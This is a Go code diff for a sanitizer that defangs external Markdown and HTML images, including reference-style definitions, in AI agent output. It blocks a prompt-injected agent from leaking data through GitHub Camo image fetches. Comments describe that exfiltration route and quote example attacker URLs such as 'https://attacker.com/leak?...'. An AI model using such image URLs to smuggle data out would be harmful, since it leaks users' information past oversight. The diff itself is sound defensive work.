@@ -43,26 +43,32 @@ var trustedImageHostSuffixes = []string{"github.com", "githubusercontent.com", "
 // SanitizeOutboundMarkdown defangs external image references in
 // agent-produced Markdown/HTML so a prompt-injected agent cannot smuggle a
 // Camo image fetch (EGR-15a) through any GhPoster output body or the
-// $GITHUB_STEP_SUMMARY trailer summary. Markdown images `![alt](url)` and raw
+// $GITHUB_STEP_SUMMARY trailer summary. Markdown images `![alt](url)`
+// (including reference-style usages `![alt][ref]`, `![ref][]`, `![ref]` whose
+// destination lives in a `[ref]: <url>` definition line) and raw
 // HTML `<img ...>` tags whose URL points at a host outside the trusted GitHub
-// domains are rewritten to removedImagePlaceholder. Content inside fenced code
-// blocks (``` and ~~~ fences) and inline code spans is left byte-identical so
-// code samples render unchanged. Strings with no image syntax at all are
-// returned untouched (byte-identical fast path).
+// domains are rewritten to removedImagePlaceholder (reference definitions with
+// external destinations have their destination replaced by `#`, so any usage
+// of the reference resolves to a local fragment Camo never fetches). Content
+// inside fenced code blocks (``` and ~~~ fences) and inline code spans is left
+// byte-identical so code samples render unchanged. Image constructs spanning
+// line breaks (e.g. alt text broken across lines) are handled. Known residual
+// gap: images assembled from parts too far apart to parse as a single
+// CommonMark construct are not detected; the direct-`gh`-CLI bypass remains
+// tracked as EGR-15b.
 func SanitizeOutboundMarkdown(md string) string {
 	if !strings.Contains(md, "!") && !strings.Contains(strings.ToLower(md), "<img") {
 		return md
 	}
 	lines := strings.Split(md, "\n")
-	var b strings.Builder
-	b.Grow(len(md))
+	// Mark fence delimiter lines and all lines inside an open fence: fenced
+	// code blocks pass through byte-identical and never contain image syntax
+	// worth rewriting.
+	isFence := make([]bool, len(lines))
 	inFence := false
 	fenceChar := byte(0)
 	fenceLen := 0
-	for idx, line := range lines {
-		if idx > 0 {
-			b.WriteByte('\n')
-		}
+	for i, line := range lines {
 		if ch, n, ok := fenceMarker(line); ok {
 			switch {
 			case !inFence:
@@ -72,11 +78,34 @@ func SanitizeOutboundMarkdown(md string) string {
 			case ch == fenceChar && n >= fenceLen:
 				inFence = false
 			}
-			// Fence delimiter lines never contain image syntax worth rewriting.
-		} else if !inFence {
-			line = sanitizeMarkdownLine(line)
+			isFence[i] = true
+			continue
 		}
-		b.WriteString(line)
+		if inFence {
+			isFence[i] = true
+		}
+	}
+	var b strings.Builder
+	b.Grow(len(md))
+	for i := 0; i < len(lines); {
+		if isFence[i] {
+			if i > 0 {
+				b.WriteByte('\n')
+			}
+			b.WriteString(lines[i])
+			i++
+			continue
+		}
+		start := i
+		for i < len(lines) && !isFence[i] {
+			i++
+		}
+		if start > 0 {
+			b.WriteByte('\n')
+		}
+		chunk := strings.Join(lines[start:i], "\n")
+		chunk = defangExternalLinkRefDefs(chunk)
+		b.WriteString(sanitizeMarkdownText(chunk))
 	}
 	return b.String()
 }
@@ -103,45 +132,149 @@ func fenceMarker(line string) (byte, int, bool) {
 	return ch, n, true
 }
 
-// sanitizeMarkdownLine rewrites external Markdown/HTML images on a single
-// line of non-code content, copying inline code spans through verbatim.
-func sanitizeMarkdownLine(line string) string {
+// sanitizeMarkdownText rewrites external Markdown/HTML images across a
+// run of non-code content, copying inline code spans through verbatim.
+// Operating over the whole run (rather than a single line) lets multi-line
+// image constructs such as `![a\nb](https://attacker.com/x)` be detected.
+func sanitizeMarkdownText(text string) string {
 	var b strings.Builder
-	b.Grow(len(line))
-	for i := 0; i < len(line); {
+	b.Grow(len(text))
+	for i := 0; i < len(text); {
 		switch {
-		case line[i] == '`':
-			n := backtickRunLen(line, i)
-			end := closingBacktickRun(line, i+n, n)
+		case text[i] == '`':
+			n := backtickRunLen(text, i)
+			end := closingBacktickRun(text, i+n, n)
 			if end < 0 {
-				// Unterminated code span: copy the rest of the line verbatim.
-				b.WriteString(line[i:])
+				// Unterminated code span: copy the rest of the text verbatim.
+				b.WriteString(text[i:])
 				return b.String()
 			}
-			b.WriteString(line[i:end])
+			b.WriteString(text[i:end])
 			i = end
-		case strings.HasPrefix(line[i:], "!["):
-			if consumed, repl, ok := parseMarkdownImage(line[i:]); ok {
+		case strings.HasPrefix(text[i:], "!["):
+			if consumed, repl, ok := parseMarkdownImage(text[i:]); ok {
 				b.WriteString(repl)
 				i += consumed
 			} else {
-				b.WriteString(line[i : i+2])
+				b.WriteString(text[i : i+2])
 				i += 2
 			}
-		case len(line)-i >= 4 && strings.EqualFold(line[i:i+4], "<img") && isHTMLTagNameBoundary(line, i+4):
-			if consumed, repl, ok := parseHTMLImgTag(line[i:]); ok {
+		case len(text)-i >= 4 && strings.EqualFold(text[i:i+4], "<img") && isHTMLTagNameBoundary(text, i+4):
+			if consumed, repl, ok := parseHTMLImgTag(text[i:]); ok {
 				b.WriteString(repl)
 				i += consumed
 			} else {
-				b.WriteString(line[i : i+4])
+				b.WriteString(text[i : i+4])
 				i += 4
 			}
 		default:
-			b.WriteByte(line[i])
+			b.WriteByte(text[i])
 			i++
 		}
 	}
 	return b.String()
+}
+
+// defangExternalLinkRefDefs rewrites link reference definition lines whose
+// destination is an external URL, replacing the destination with a `#` local
+// fragment. Reference-style image usages (`![alt][ref]`, `![ref][]`,
+// `![ref]`) resolve through these definitions, so without this pass an
+// external URL hidden in `[ref]: https://attacker.com/leak?...` would still
+// be fetched by Camo even after the inline forms are defanged (EGR-15a).
+// Definition lines with relative/fragment/trusted destinations pass through.
+func defangExternalLinkRefDefs(text string) string {
+	lines := strings.Split(text, "\n")
+	for i, line := range lines {
+		if fixed, ok := defangExternalLinkRefDef(line); ok {
+			lines[i] = fixed
+		}
+	}
+	return strings.Join(lines, "\n")
+}
+
+// defangExternalLinkRefDef checks whether line is a CommonMark link reference
+// definition (`[label]: destination`) whose destination is external, and if so
+// returns the line with the destination replaced by `#`. ok is false when the
+// line is not a definition, the destination is internal, or it is malformed.
+func defangExternalLinkRefDef(line string) (string, bool) {
+	i := 0
+	for i < len(line) && i < 3 && (line[i] == ' ' || line[i] == '\t') {
+		i++
+	}
+	if i >= len(line) || line[i] != '[' || insideInlineCode(line, i) {
+		return "", false
+	}
+	// Label: brackets up to the first unescaped ']'; a nested '[' is not
+	// allowed in a label.
+	labelEnd := -1
+	for j := i + 1; j < len(line); j++ {
+		switch {
+		case line[j] == '\\':
+			j++
+			continue
+		case line[j] == '[':
+			return "", false
+		case line[j] == ']':
+			labelEnd = j
+		}
+		if labelEnd >= 0 {
+			break
+		}
+	}
+	if labelEnd <= i+1 {
+		return "", false
+	}
+	rest := line[labelEnd+1:]
+	trimmed := strings.TrimLeft(rest, " \t")
+	if !strings.HasPrefix(trimmed, ":") {
+		return "", false
+	}
+	afterColon := trimmed[1:]
+	dest := strings.TrimLeft(afterColon, " \t")
+	var raw string
+	if strings.HasPrefix(dest, "<") {
+		end := strings.IndexByte(dest, '>')
+		if end < 0 {
+			return "", false
+		}
+		raw = dest[1:end]
+	} else {
+		n := 0
+		for n < len(dest) && dest[n] != ' ' && dest[n] != '\t' {
+			n++
+		}
+		raw = dest[:n]
+	}
+	if raw == "" || !isExternalImageURL(raw) {
+		return "", false
+	}
+	// Replace the destination with a '#' local fragment, preserving the label
+	// and everything before the destination (including any inline comment).
+	destStart := len(line) - len(dest)
+	return line[:destStart] + "#", true
+}
+
+// insideInlineCode reports whether offset i on a line falls inside an inline
+// code span opened earlier on the same line, so code samples containing
+// link-reference-definition-looking text pass through byte-identical.
+func insideInlineCode(line string, i int) bool {
+	for j := 0; j < i; {
+		if line[j] != '`' {
+			j++
+			continue
+		}
+		n := backtickRunLen(line, j)
+		end := closingBacktickRun(line, j+n, n)
+		if end < 0 {
+			// Unterminated span: the rest of the line is code.
+			return true
+		}
+		if end > i {
+			return true
+		}
+		j = end
+	}
+	return false
 }
 
 func backtickRunLen(s string, i int) int {
